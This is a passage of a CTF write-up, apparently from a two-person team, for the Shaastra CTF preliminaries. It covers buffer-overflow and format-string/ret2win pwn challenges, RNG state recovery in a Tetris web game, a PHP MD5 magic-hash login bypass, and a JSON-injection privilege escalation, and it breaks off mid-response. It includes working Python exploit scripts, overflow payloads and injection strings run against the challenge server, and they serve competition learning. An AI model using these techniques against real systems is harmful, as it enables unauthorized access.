+<li><strong>Non-PIE</strong> (<code>EXEC</code>, loaded at fixed <code>0x400000</code>) and <strong>not stripped</strong>, with
+  symbols <code>main</code> / <code>vuln</code> and DWARF debug info naming <code>buffer</code>, <code>access_level</code>, <code>flag</code>.</li>
+<li>Compiled with <code>-fno-stack-protector</code> (visible in <code>.comment</code> via <code>strings err</code>),
+  so a stack overflow will not trip a canary check.</li>
+</ul>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>12_err_file_symbols.png</code> — <code>file err</code> output (non-PIE, not stripped) and the
+  <code>nm</code> lines for <code>main</code>/<code>vuln</code>, plus the <code>strings</code> lines for the prompt/flag/404.</li>
+</ul>
+<h2>Step 2 — Reverse <code>vuln()</code></h2>
+<pre><code class="language-bash">objdump -d -S -M intel err
+</code></pre>
+<p>Reconstructed logic of <code>vuln()</code> at <code>0x40120a</code>:</p>
+<pre><code class="language-c">void vuln(void) {
+    int access_level = 0;          // [rbp-0x4]
+    char buffer[...];              // [rbp-0x50]
+    printf(&quot;Enter your username: &quot;);
+    fflush(stdout);
+    scanf(&quot;%s&quot;, buffer);           // &lt;-- unbounded %s: the bug
+    if (access_level == 1337) {    // cmp DWORD PTR [rbp-0x4], 0x539
+        FILE *f = fopen(&quot;flag.txt&quot;, &quot;r&quot;);
+        ...
+        printf(&quot;y0u'v3 g0t 1t ! Fl@g: %s\n&quot;, flag);
+    } else {
+        puts(&quot;Error 404 !&quot;);
+    }
+}
+</code></pre>
+<p>Key assembly:</p>
+<pre><code class="language-asm">40125e: cmp DWORD PTR [rbp-0x4], 0x539   ; access_level == 1337 ?
+401265: jne 4012e0                        ; else &quot;Error 404 !&quot;
+</code></pre>
+<p>Offset arithmetic:</p>
+<pre><code class="language-text">buffer       at rbp-0x50
+access_level at rbp-0x04
+distance     = 0x50 - 0x04 = 0x4c = 76 bytes
+</code></pre>
+<p>So: send <strong>76 filler bytes</strong>, then overwrite <code>access_level</code> with
+<strong>1337 = <code>0x539</code></strong> in little-endian (<code>39 05 00 00</code>).</p>
+<p>Notes on the payload bytes:</p>
+<ul>
+<li><code>scanf("%s")</code> stops only at whitespace/EOF. <code>0x39</code> (<code>9</code>), <code>0x05</code>, and <code>0x00</code>
+  are all non-whitespace, so the null bytes in <code>1337</code> are stored into the buffer
+  correctly when sent over a socket.</li>
+<li><code>scanf</code> also appends a terminating NUL one byte past our payload (landing on
+  the saved-RBP low byte). That is harmless here: the flag is printed <em>before</em>
+  the function returns.</li>
+</ul>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>13_err_objdump_vuln.png</code> — <code>objdump -d -M intel err</code> for <code>vuln</code>, with these
+  lines visible/highlighted: the <code>scanf</code> call with <code>lea rax,[rbp-0x50]</code>, and
+  <code>cmp DWORD PTR [rbp-0x4],0x539</code> followed by the <code>jne</code> to "Error 404 !".</li>
+</ul>
+<h2>Step 3 — Exploit the live service</h2>
+<p><code>nc</code> alone is awkward for sending raw <code>\x00</code> bytes, so use a tiny stdlib-only
+Python socket script (<code>solve_error404.py</code>):</p>
+<pre><code class="language-python">import socket, struct
+
+HOST, PORT = &quot;34.100.195.217&quot;, 5001
+
+# 76 bytes to reach access_level at [rbp-0x4], then 1337 little-endian
+payload = b&quot;A&quot; * 76 + struct.pack(&quot;&lt;I&quot;, 1337)
+assert len(payload) == 80
+
+s = socket.create_connection((HOST, PORT), timeout=5)
+s.settimeout(3)
+print(s.recv(4096).decode(errors=&quot;replace&quot;), end=&quot;&quot;)   # &quot;Enter your username: &quot;
+s.sendall(payload + b&quot;\n&quot;)
+
+out = b&quot;&quot;
+try:
+    while True:
+        chunk = s.recv(4096)
+        if not chunk:
+            break
+        out += chunk
+except socket.timeout:
+    pass
+
+print(out.decode(errors=&quot;replace&quot;))
+s.close()
+</code></pre>
+<pre><code class="language-bash">python3 solve_error404.py
+</code></pre>
+<pre><code class="language-text">Enter your username:
+y0u'v3 g0t 1t ! Fl@g: Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}
+</code></pre>
+<h3>📸 Screenshot to take</h3>
+<ul>
+<li><code>14_error404_exploit_run.png</code> — terminal running <code>python3 solve_error404.py</code>
+  showing the prompt and the full server response containing the flag
+  (this one screenshot can serve as both the exploit proof and the flag shot).</li>
+<li>Optional alternative shot: <code>14b_error404_nc.png</code> — a plain
+  <code>nc 34.100.195.217 5001</code> session showing the prompt → <code>Error 404 !</code> behaviour
+  with a normal username (good "before" picture).</li>
+</ul>
+<h2>Dead ends / gotchas</h2>
+<ul>
+<li><strong>Local run fails on this WSL install:</strong> <code>./err</code> aborts with
+  <code>version 'GLIBC_2.38' not found (required by ./err)</code> because the binary was
+  built against a newer glibc (<code>__isoc23_scanf@GLIBC_2.38</code>) than the local WSL
+  Ubuntu provides. The offset/logic from disassembly is still valid, and the
+  same payload works unchanged against the live server. (On a newer Ubuntu
+  24.04+ you can also test locally with a dummy <code>flag.txt</code>.)</li>
+<li>Typing the payload by hand in <code>nc</code> won't send the <code>\x00\x00</code> bytes reliably —
+  always send binary payloads from Python (<code>struct.pack</code>) or pwntools.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{th3_c4k3_w4s_4_l13_but_th3_0v3rfl0w_w4s_r34l}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>8. pwn / DYnasty <span class="tag">pwn</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> pwn / DYnasty (320 pts)<br>
+<strong>Service:</strong> <code>nc 34.100.195.217 5000</code><br>
+<strong>Flag:</strong> <code>Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>An old-guard gatekeeper stands between you and the DYnasty vault. It echoes back who you claim to be, asks for one more word, and refuses to hand over anything else—and this time, there's no source code to hold your hand.</p>
+<p>Download the attached binary (<code>DYnasty</code>) to analyze it locally, then exploit the live service to get the flag: <code>nc 34.100.195.217 5000</code></p>
+<p>Flag format: <code>Shaastra{...}</code></p>
+</blockquote>
+<h2>Step 1 — Identify the binary</h2>
+<pre><code class="language-bash">file DYnasty
+strings -a DYnasty
+</code></pre>
+<pre><code class="language-text">DYnasty: ELF 64-bit LSB pie executable, x86-64, version 1 (SYSV),
+         dynamically linked, not stripped
+cat D_A_flag.txt
+Enter input: 
+Enter input again: 
+</code></pre>
+<p>It is a PIE binary with only <code>printf</code>/<code>scanf</code>/<code>putchar</code>/<code>system</code> imports
+(<code>__isoc23_scanf@GLIBC_2.38</code>). It is not stripped, so the symbols <code>_Z2pfv</code>
+(<code>p()</code>), <code>_Z4vulnv</code> (<code>vuln()</code>), and <code>main</code> are visible. Protections:
+no stack canary (<code>__stack_chk_fail</code> is absent), NX enabled
+(<code>GNU_STACK</code> is <code>rw-</code>), and partial RELRO. The string <code>cat D_A_flag.txt</code>
+is the payload of the hidden helper <code>p()</code> — jumping there runs
+<code>system("cat D_A_flag.txt")</code>.</p>
+<h2>Step 2 — Reverse <code>vuln()</code> and <code>p()</code></h2>
+<p>Disassembly (<code>objdump -d -M intel DYnasty</code>), PIE offsets:</p>
+<pre><code class="language-c">void p() {                          // 0x1169
+    system(&quot;cat D_A_flag.txt&quot;);     // string at 0x2004
+}
+
+void vuln() {                       // 0x117f
+    char buf[0x40];                 // [rbp-0x40]
+    printf(&quot;Enter input: &quot;);
+    scanf(&quot;%s&quot;, buf);               // 0x2023 = &quot;%s&quot;
+    printf(buf);                    // &lt;-- format string bug: buf is the format
+    putchar('\n');
+    printf(&quot;Enter input again: &quot;);
+    scanf(&quot;%s&quot;, buf);               // &lt;-- unbounded: stack overflow
+}
+</code></pre>
+<p>Two bugs in one function:</p>
+<ol>
+<li><strong>Format string</strong> (<code>printf(buf)</code>): send <code>%N$p</code> to leak stack qwords.</li>
+<li><strong>Stack overflow</strong> (second <code>scanf("%s", buf)</code> with a 0x40-byte buffer):
+   offset to saved RIP is <code>0x40 (buf) + 8 (saved RBP) = 0x48</code>.</li>
+</ol>
+<p>There is no <code>puts</code>/<code>gets</code> echo after the second read, and no canary check
+visible — only the two <code>scanf</code>s, so a classic ret2win works once PIE is known.</p>
+<h2>Step 3 — Leak PIE with <code>%15$p</code></h2>
+<p>The saved return address into <code>main</code> (after <code>call vuln</code>, at PIE offset
+<code>0x120c</code>: <code>mov eax,0</code>) sits at stack position 15 for the first <code>printf</code>:</p>
+<pre><code class="language-bash">$ nc 34.100.195.217 5000
+Enter input: %15$p
+0x5d4f20ed420c
+Enter input again:
+</code></pre>
+<p><code>PIE_base = leak - 0x120c</code>. Targets:</p>
+<pre><code class="language-text">p()          = base + 0x1169
+ret gadget   = base + 0x101a   # 'ret' in _init tail, for stack alignment before system()
+</code></pre>
+<h2>Step 4 — The whitespace trap (and the fix)</h2>
+<p>A naive payload fails with empty output. The second <code>scanf("%s", ...)</code> stops
+at <strong>whitespace bytes</strong> (<code>09 0a 0b 0c 0d 20</code>). PIE addresses routinely contain
+them — e.g. for base <code>0x5d4c210d1000</code>:</p>
+<pre><code class="language-text">ret = 0x5d4c210d201a -&gt; bytes 1a 20 0d 21 ...   (' ' and CR truncate the %s read)
+p   = 0x5d4c210d2169 -&gt; bytes 69 21 0d 21 ...
+</code></pre>
+<p><code>scanf</code> stops at the <code>0x20</code>, so saved RIP gets only a partial overwrite and
+the process crashes silently. Fix: reconnect (each connection gets a fresh
+PIE base), leak again, and <strong>only send the payload when neither address
+contains a whitespace byte</strong>. <code>exploit2.py</code> loops this check (typically
+succeeds within a couple of tries):</p>
+<pre><code class="language-python">WS = {0x09, 0x0a, 0x0b, 0x0c, 0x0d, 0x20}
+def clean(addr):
+    return all(b not in WS for b in struct.pack('&lt;Q', addr))
+
+# ... leak ...
+if clean(p_func) and clean(ret):
+    payload = b'A'*0x40 + b'B'*8 + struct.pack('&lt;Q', ret) + struct.pack('&lt;Q', p_func)
+    s.sendall(payload + b'\n')
+</code></pre>
+<p>Note the <code>B*8</code> fills the saved-RBP slot; the single <code>ret</code> gadget before <code>p()</code>
+keeps <code>rsp</code> 16-byte aligned for <code>system()</code>'s SSE code paths. NUL bytes in the
+address are fine — <code>scanf</code> %s stores them as ordinary non-whitespace input.</p>
+<h2>Step 5 — Exploit run</h2>
+<pre><code class="language-text">attempt 1: leak=0x5d4f20ed420c base=0x5d4f20ed3000 clean=False
+attempt 2: leak=0x5f77e930020c base=0x5f77e92ff000 clean=True
+FINAL: b'Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}\n'
+</code></pre>
+<p>Flag submitted on the platform: <code>Flag successfully submitted!</code>.</p>
+<h2>Dead ends</h2>
+<ul>
+<li>Sending the overflow on the first clean-looking leak without checking the
+  address bytes: <code>scanf %s</code> silently truncates at <code>0x20</code>/<code>0x0d</code> inside the
+  addresses (empty output, no crash message — the socket just closes).</li>
+<li>Trying to use the format string twice, or leaking with <code>%15$p</code> on the
+  second read: the second <code>scanf</code> input is never printed, so the leak must
+  happen on the first <code>printf(buf)</code>.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>9. web / Laggy Tetris <span class="tag">web</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> web / Laggy Tetris (477 pts)<br>
+<strong>Target:</strong> <code>http://34.100.195.217:8081</code><br>
+<strong>Flag:</strong> <code>Shaastra{n3v3r_g0nn4_g1v3_y0u_4n_I_p13c3}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>The arcade cabinet in the back room has a terrible link to its controller: it only reads your buttons once every two seconds, but it reads everything you pressed. The house rules say clear 50 lines before the cabinet gets bored of you.</p>
+<p>Nobody has managed it by hand.</p>
+<p>Cabinet: http://34.100.195.217:8081</p>
+<p>Attached: <code>laggy-tetris-dist.tar.gz</code> (Rust server + engine + web client)</p>
+<p>Flag format: <code>Shaastra{...}</code></p>
+</blockquote>
+<h2>Files provided</h2>
+<pre><code class="language-text">laggy-tetris/
+├── Cargo.toml / Cargo.lock
+├── engine/src/lib.rs        # deterministic Tetris rules engine
+├── server/src/main.rs       # axum HTTP API: /api/start, /api/play
+└── web/                     # index.html, theme.js, theme.css
+</code></pre>
+<h2>Step 1 — Understand the game and its time limits</h2>
+<p>From <code>engine/src/lib.rs</code>:</p>
+<ul>
+<li>Board is 10×20, pieces are standard 7-bag randomiser (<code>I J L O S T Z</code>).</li>
+<li><code>TARGET_LINES = 50</code>, <code>MAX_WINDOWS = 15</code>, <code>WINDOW_MS = 2000</code>, <code>MAX_ACTIONS_PER_WINDOW = 64</code>.</li>
+<li>Every 2nd window (<code>GARBAGE_EVERY = 2</code>), one garbage row with a single random hole is pushed up from the bottom.</li>
+<li>A window applies all queued characters (<code>L R X Z D H</code>), then applies one gravity step (<code>try_move(0,1)</code>; locks the piece if blocked), increments <code>windows</code>, adds garbage when needed, and loses if the window budget is exhausted before reaching 50 lines.</li>
+<li><code>H</code> is a hard drop: it drops the piece to the lowest position and locks it immediately, spawning the next piece.</li>
+</ul>
+<p>From <code>server/src/main.rs</code>:</p>
+<ul>
+<li><code>POST /api/start</code> with <code>{}</code> returns:</li>
+<li>a signed <code>token</code> (<code>nonce.issued_ms.HMAC</code>),</li>
+<li><code>deal</code> — the first <strong>6 bags = 42 pieces</strong> in queue order,</li>
+<li><code>scores</code> — <strong>4 raw leaked xorshift128+ outputs</strong> (<code>next() &gt;&gt; 12</code>) shown as the cabinet's high-score table,</li>
+<li>rules constants.</li>
+<li>The RNG seed is never returned; it is derived server-side with HMAC from the token and the server's secret.</li>
+<li><code>POST /api/play</code> accepts <code>{token, windows}</code>. Windows can be submitted once each 2-second lag period has elapsed (<code>elapsed + 500 &gt;= len(windows)*2000</code>), and the whole session expires <code>15*2000 + 15000 = 45s</code> after issue.</li>
+<li>Submitted windows are replayed deterministically from scratch (<code>engine::replay(seed, &amp;windows)</code>), and previously submitted windows are frozen (prefix must match exactly).</li>
+<li>On <code>Status::Won</code>, the response includes the static flag.</li>
+</ul>
+<p>Key idea: the game is fully deterministic, and the <strong>opening deal plus the 4 leaked RNG outputs</strong> are enough to recover the RNG state, predict every future piece and garbage-hole position, and plan a winning 15-window action sequence offline.</p>
+<h2>Step 2 — Capture a live <code>/api/start</code></h2>
+<pre><code class="language-bash">curl -sS -X POST http://34.100.195.217:8081/api/start \
+  -H 'Content-Type: application/json' -d '{}'
+</code></pre>
+<p>Response (excerpt):</p>
+<pre><code class="language-json">{&quot;deal&quot;:&quot;OJTLZISOSIZLTJOILTSZJOLSZIJTTJZIOLSZSLITJO&quot;,
+ &quot;max_actions&quot;:64,&quot;max_windows&quot;:15,
+ &quot;scores&quot;:[3723536139865798,1072503976882569,4051659754534270,29983803772135],
+ &quot;target_lines&quot;:50,
+ &quot;token&quot;:&quot;48a4436b3b6c2b8314140ed048fdbbc2.1797606256692.cfe3749b...&quot;,
+ &quot;window_ms&quot;:2000}
+</code></pre>
+<h2>Step 3 — Recover the xorshift128+ state from <code>scores</code> + <code>deal</code></h2>
+<p>The engine's RNG is standard xorshift128+:</p>
+<pre><code class="language-rust">pub fn next(&amp;mut self) -&gt; u64 {
+    let mut s1 = self.s[0];
+    let s0 = self.s[1];
+    self.s[0] = s0;
+    s1 ^= s1 &lt;&lt; 23;
+    self.s[1] = s1 ^ s0 ^ (s1 &gt;&gt; 18) ^ (s0 &gt;&gt; 5);
+    self.s[1].wrapping_add(s0)
+}
+pub fn below(&amp;mut self, n: u64) -&gt; u64 {
+    ((self.next() &gt;&gt; 11) * n) &gt;&gt; 53
+}
+</code></pre>
+<ul>
+<li><code>scores</code> are <code>next() &gt;&gt; 12</code> for the first 4 outputs → top <strong>52 bits</strong> of each output are known.</li>
+<li><code>deal</code> is 6 Fisher–Yates bags. Each bag consumes 6 <code>below(n)</code> calls with <code>n = 7,6,5,4,3,2</code>; the resulting 7-piece permutation constrains the top bits of each output (<code>((out &gt;&gt; 11) * n) &gt;&gt; 53 == j</code>).</li>
+</ul>
+<p>We encoded both as a z3 <code>BitVec(64)</code> model (<code>solver/recover.py</code>). Solving from the 4 scores alone is fast (~1–2s) because 4×52 = 208 observed bits exceed the 128-bit state; the recovered state was then verified against the full opening deal. A slower fallback with the full bag-permutation constraints was implemented but not needed.</p>
+<pre><code class="language-python">a0, b0 = BitVec(&quot;a0&quot;, 64), BitVec(&quot;b0&quot;, 64)
+
+def step(a, b):
+    x  = a ^ (a &lt;&lt; 23)
+    nb = x ^ b ^ LShR(x, 18) ^ LShR(b, 5)
+    return b, nb, nb + b
+
+# 4 leaked scores
+for sc in scores:
+    a, b, o = step(a, b)
+    s.add(LShR(o, 12) == BitVecVal(sc, 64))
+
+# ... plus the 42 opening-bag below(n) constraints (fallback / verification)
+</code></pre>
+<p>Recovered seed for the captured session:</p>
+<pre><code class="language-text">a0c9c1eba7896e181c06ac6f7a29a307
+</code></pre>
+<h2>Step 4 — Port the engine and verify end-to-end</h2>
+<p>The rules engine was ported to Python (<code>solver/engine.py</code>), mirroring:</p>
+<ul>
+<li>xorshift128+ and <code>below(n)</code>,</li>
+<li>piece shapes and SRS kick tables (<code>KICK_I</code>, <code>KICK_JLSTZ</code>),</li>
+<li>rotation state, wall kicks, hard drop, line clear, locking,</li>
+<li>garbage insertion with random hole, window gravity/accounting, win/loss.</li>
+</ul>
+<p>Self-tests from the Rust source passed (<code>rng_vector</code>: state <code>(1,2)</code> → <code>8388645</code>, bag permutations, replay determinism). The port was also validated against the <strong>live server</strong>: a fresh session submitted a trivial <code>["H"]</code> window, and the server's returned board and <code>lines</code> matched the local replay exactly.</p>
+<h2>Step 5 — Plan a winning run</h2>
+<p>With the RNG state known, every future piece and garbage hole is predictable. A greedy heuristic planner (<code>solver/planner.py</code>) simulates the real game engine and, for each current piece, enumerates reachable placements:</p>
+<ul>
+<li>rotations from <code>["", "X", "Z", "XX", "ZZ"]</code> (SRS kicks included),</li>
+<li>horizontal moves to target columns <code>-4 .. W+3</code> (important: the piece origin may sit outside the 10-wide board, e.g. a vertical <code>I</code> in column 0 has origin <code>x = -2</code>),</li>
+<li>hard drop <code>H</code>,</li>
+<li>deduplicates identical resulting states and evaluates the board with the classic Tetris heuristic:</li>
+</ul>
+<pre><code class="language-python">score = 1.2 * lines_cleared
+      - 0.51 * aggregate_height
+      - 0.36 * holes
+      - 0.18 * bumpiness
+</code></pre>
+<p>Placed actions are packed into windows up to 64 actions. Piece placements are never split across a window boundary (gravity at <code>end_window</code> would corrupt the intended sequence); if the next placement does not fit in the remaining budget, the window ends and the next one starts fresh. This is deterministic from the seed, so the whole run can be computed before submitting.</p>
+<p>On the captured seed the planner won in <strong>9 windows</strong> with 50 lines (136 pieces, 4 garbage rows).</p>
+<p>Robustness test on 8 random seeds: 8/8 wins in 8–9 windows.</p>
+<h2>Step 6 — Execute the live solve inside the 45s session budget</h2>
+<p>Because each <code>/api/start</code> issues a new random token/seed and the session expires 45s after issue, the live script (<code>solver/live.py</code>) performs:</p>
+<ol>
+<li><code>POST /api/start</code> → token, deal, scores.</li>
+<li>Recover seed (~2s) and verify against deal.</li>
+<li>Plan all windows (~4.5–5.5s), replay locally to confirm <code>won</code> and <code>lines &gt;= 50</code>.</li>
+<li>Wait until server-side <code>elapsed &gt;= len(windows)*2000</code> (+ margin), then <code>POST /api/play</code> with <code>{token, windows}</code>.</li>
+<li>If the server responds <code>425 too_early</code>, parse the "Wait about N ms" hint and retry; otherwise print the returned flag.</li>
+</ol>
+<p>Live run log:</p>
+<pre><code class="language-text">start HTTP 200
+recover: sat 2.15s seed 9765ad15f0fd81567ff4e491e3dc1bfc total 2.35s
+plan: status=won lines=50 windows=8 locked=121 garbage=3 time=4.52s total 6.87s
+elapsed=5889ms need=16000ms wait=10411ms
+play attempt 1: HTTP 200
+final HTTP 200
+status: won lines: 50 windows: 7
+FLAG: Shaastra{n3v3r_g0nn4_g1v3_y0u_4n_I_p13c3}
+</code></pre>
+<p>Flag submitted on the platform: <code>Flag successfully submitted!</code>.</p>
+<h2>Why the obvious approaches fail</h2>
+<ul>
+<li><strong>Playing manually / blind</strong>: 50 lines before 15 windows is impossible by hand, and future pieces are unknown to the client (only the first 42-piece deal is returned by <code>/api/start</code>; future bags come from hidden RNG state).</li>
+<li><strong>Skipping RNG recovery</strong>: 42 known pieces alone contribute at most ~16 lines; the 7 garbage rows contribute only 63 cells. Clearing 50 lines requires ~110–140 locked pieces, so future pieces must be predicted.</li>
+<li><strong>Brute-forcing or tampering with the token</strong>: token is HMAC-SHA256 signed; the seed is derived from HMAC(secret, token body), not exposed. The server re-validates every play request.</li>
+<li><strong>Submitting windows in the wrong order / editing history</strong>: <code>/api/play</code> rejects out-of-order submissions with <code>425 too_early</code> and rejects any change to already-submitted windows with <code>409 history_changed</code>.</li>
+<li><strong>Missing off-board piece origins</strong>: the first planner version only tried origin columns <code>0..9</code>; it left column-0 wells unreachable and topped out. Allowing origins <code>-4..13</code> fixed it (vertical I at <code>x = -2</code> lands in column 0).</li>
+<li><strong>Trying to take too long to recover the seed</strong>: full scores+deal z3 solve took ~17–22s; solving scores-only takes ~1–2s, leaving plenty of the 45s session budget for planning and the 2s/window wait.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{n3v3r_g0nn4_g1v3_y0u_4n_I_p13c3}
+</code></pre>
+    </section>
+    
+</div>
+
+<div class="part">
+<div class="part-banner">
+  <h1>Part 2 — George Raju</h1>
+  <p>Web · OSINT — 7 challenges</p>
+</div>
+<p>My half focused on the web and OSINT challenges. For web challenges I read the client code and responses first, then tested the smallest hypothesis that could explain the behaviour. For OSINT I followed only the clues in the provided artifacts and the fictional accounts they linked to, keeping the investigation within the challenge scope. The sections below record the tools, reasoning, dead ends and defensive lessons in my own words.</p>
+
+    <section class="challenge">
+      <h2>1. web / Php Login <span class="tag">web</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> web / Php Login (104 pts)<br>
+<strong>Target:</strong> <code>http://34.100.195.217:8084</code><br>
+<strong>Flag:</strong> <code>Shaastra{w0w_u_g03_y03r_a45w3r}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>SHAASTRA LEGACY VAULT — Authentication Node v0.9.4. The system status banner brags that encryption is MD5. Maybe that's not just a joke.</p>
+<p><code>http://34.100.195.217:8084</code></p>
+<p>Flag format: <code>Shaastra{...}</code></p>
+</blockquote>
+<h2>Step 1 - Inspect the login page</h2>
+<p>The page is a small PHP login form (<code>Server: Apache/2.4.72 (Debian)</code>, <code>X-Powered-By: PHP/8.6.1</code>). The footer says:</p>
+<pre><code class="language-text">SYSTEM STATUS: ONLINE | ENCRYPTION: MD5 (DEPRECATED)
+</code></pre>
+<p>and an HTML comment says the hash is currently set to something and should be upgraded to bcrypt.</p>
+<h2>Step 2 - Recognise the MD5 loose-comparison issue</h2>
+<p>A common PHP mistake is comparing password hashes with <code>==</code> instead of <code>===</code>. In PHP 8, two numeric strings are compared numerically. A hex MD5 digest of the form <code>0e[0-9]+</code> is interpreted as the number zero. If the stored hash is also of that form, any password whose MD5 starts with <code>0e</code> and contains only digits afterwards satisfies the loose comparison.</p>
+<p>A well-known password with that property is <code>240610708</code>:</p>
+<pre><code class="language-text">md5(&quot;240610708&quot;) = 0e462097431906509019562988736854
+</code></pre>
+<h2>Step 3 - Submit the password</h2>
+<pre><code class="language-bash">curl -sS -X POST http://34.100.195.217:8084/ --data &quot;password=240610708&quot;
+</code></pre>
+<p>The response contained:</p>
+<pre><code class="language-html">Access Granted! Welcome back. Flag: Shaastra{w0w_u_g03_y03r_a45w3r}
+</code></pre>
+<h2>Remediation</h2>
+<ul>
+<li>Never store passwords with MD5 (or any fast unsalted hash). Use <code>password_hash()</code> with <code>PASSWORD_DEFAULT</code> / Argon2id and verify with <code>password_verify()</code>.</li>
+<li>Use strict comparison (<code>===</code>) or <code>hash_equals()</code> for digest comparisons.</li>
+<li>Do not rely on loose typing for authentication decisions.</li>
+</ul>
+<h2>Flag</h2>
+<pre><code class="language-text">Shaastra{w0w_u_g03_y03r_a45w3r}
+</code></pre>
+    </section>
+    
+
+    <section class="challenge">
+      <h2>2. web / 404 <span class="tag">web</span></h2>
+      <blockquote>
+<p><strong>Event:</strong> Shaastra CTF Prelims Round 2<br>
+<strong>Date solved:</strong> 18 December 2026<br>
+<strong>Challenge:</strong> web / 404 (219 pts)<br>
+<strong>Target:</strong> <code>http://34.100.195.217:8082</code><br>
+<strong>Flag:</strong> <code>Shaastra{th353_4r3_n0t_th3_p4g3s_y0u_4r3_l00k1ng_f0r}</code></p>
+</blockquote>
+<h2>Challenge description (as given)</h2>
+<blockquote>
+<p>Someone sent you this link. It leads nowhere... or does it?</p>
+<p>Keep your team token handy. Everything here is fictional; the "teams" you
+will meet are just your fellow players.</p>
+<p><code>http://34.100.195.217:8082</code></p>
+</blockquote>
+<h2>Step 1 — Inspect the 404 page</h2>
+<p><code>GET /</code> returns <code>404 Not Found</code>, but the HTML contains a hidden report form:</p>
+<pre><code class="language-html">&lt;button id=&quot;open&quot;&gt;Report this broken link&lt;/button&gt;
+&lt;!-- tickets are filed as JSON --&gt;
+</code></pre>
+<p>The inline script shows the API and the two localStorage keys:</p>
+<pre><code class="language-js">const K = 'nf_tok', V = 'nf_vault';
+
+async function api(path, opt = {}) {
+  const h = {
+    'X-Team-Token': localStorage.getItem(K) || '',
+    ...(opt.body ? { 'Content-Type': 'application/json' } : {})
+  };
+  const v = localStorage.getItem(V);
+  if (v) h['X-Vault'] = v;
+  const r = await fetch(path, {...opt, headers: h});
+  return [r, await r.json().catch(() =&gt; ({}))];
+}
+</code></pre>
+<p>Submitting the form calls:</p>
+<pre><code class="language-text">POST /api/report
+X-Team-Token: &lt;team token&gt;
+Content-Type: application/json
+
+{&quot;message&quot;:&quot;...&quot;}
+</code></pre>
+<h2>Step 2 — Obtain a valid team token</h2>
+<p>The rCTF profile page has a <strong>Reveal</strong> button under <em>Team Invite</em>. The URL is:</p>
+<pre><code class="language-text">http://34.14.161.157/login?token=&lt;url-encoded token&gt;
+</code></pre>
+<p>That token is URL-encoded. Decoding <code>%2F</code> → <code>/</code> and <code>%2B</code> → <code>+</code> gave a token
+accepted by the challenge API as <code>X-Team-Token</code>.</p>
+<p>The rCTF browser session token in <code>localStorage.token</code> was <strong>not</strong> accepted:</p>
+<pre><code class="language-text">{&quot;error&quot;:&quot;invalid_team_token&quot;,&quot;message&quot;:&quot;your team token was not accepted:
+ The token provided is invalid.. Use the team token from your rCTF profile,
+ not your password&quot;}
+</code></pre>
+<h2>Step 3 — JSON injection in <code>/api/report</code></h2>
+<p>A normal report returns the ticket exactly as constructed:</p>
+<pre><code class="language-json">{
+  &quot;ok&quot;: true,
+  &quot;raw&quot;: &quot;{\&quot;reporter\&quot;:\&quot;Bit By Bit\&quot;,\&quot;visibility\&quot;:\&quot;public\&quot;,\&quot;note\&quot;:\&quot;hello\&quot;}&quot;,
+  &quot;status&quot;: &quot;received&quot;,
+  &quot;ticket&quot;: {
+    &quot;note&quot;: &quot;hello&quot;,
+    &quot;reporter&quot;: &quot;Bit By Bit&quot;,
+    &quot;visibility&quot;: &quot;public&quot;
+  },
+  &quot;ticket_id&quot;: &quot;...&quot;
+}
+</code></pre>
+<p>The server builds the ticket JSON by string interpolation without escaping the
+note. Supplying a <code>message</code> containing <code>", "visibility":"internal</code> breaks out
+of the <code>note</code> string and adds a second <code>visibility</code> field:</p>
+<pre><code class="language-json">{&quot;message&quot;: &quot;probe newline\&quot;, \&quot;visibility\&quot;:\&quot;internal&quot;}
+</code></pre>
+<p>The resulting raw ticket becomes:</p>
+<pre><code class="language-json">{&quot;reporter&quot;:&quot;Bit By Bit&quot;,&quot;visibility&quot;:&quot;public&quot;,&quot;note&quot;:&quot;probe newline&quot;, &quot;visibility&quot;:&quot;internal&quot;}
+</code></pre>
+<p>The duplicate key resolves to <code>internal</code>, so the report is escalated and the
+server hands back the staff vault credentials:</p>
+<pre><code class="language-json">{
+  &quot;ok&quot;: true,
+  &quot;staff&quot;: {
+    &quot;app&quot;: &quot;/static/triage.js&quot;,
+    &quot;vault&quot;: &quot;&lt;redacted vault token&gt;&quot;
+  },
+  &quot;status&quot;: &quot;escalated&quot;,
+  &quot;ticket&quot;: {
+    &quot;note&quot;: &quot;probe newline&quot;,
+    &quot;reporter&quot;: &quot;Bit By Bit&quot;,
+    &quot;visibility&quot;: &quot;internal&quot;
+  },
+  &quot;ticket_id&quot;: &quot;...&quot;
+}
+</code></pre>
+<h2>Step 4 — Access the staff triage vault</h2>
+<p>Fetch <code>/static/triage.js</code> to see the vault endpoints. All vault requests use
+the two headers <code>X-Team-Token</code> and <code>X-Vault</code>:</p>
+<pre><code class="language-text">GET  /api/vault/me
+GET  /api/vault/snapshot
+POST /api/vault/ruin       {&quot;target&quot;:&quot;&lt;team id&gt;&quot;}
+POST /api/vault/unhide     {}
+</code></pre>
+<p><code>GET /api/vault/me</code> returns the rules:</p>
+<pre><code class="language-json">{
+  &quot;can_unhide&quot;: false,
+  &quot;count&quot;: 0,
+  &quot;has_flag&quot;: false,
+  &quot;own_flag&quot;: null,
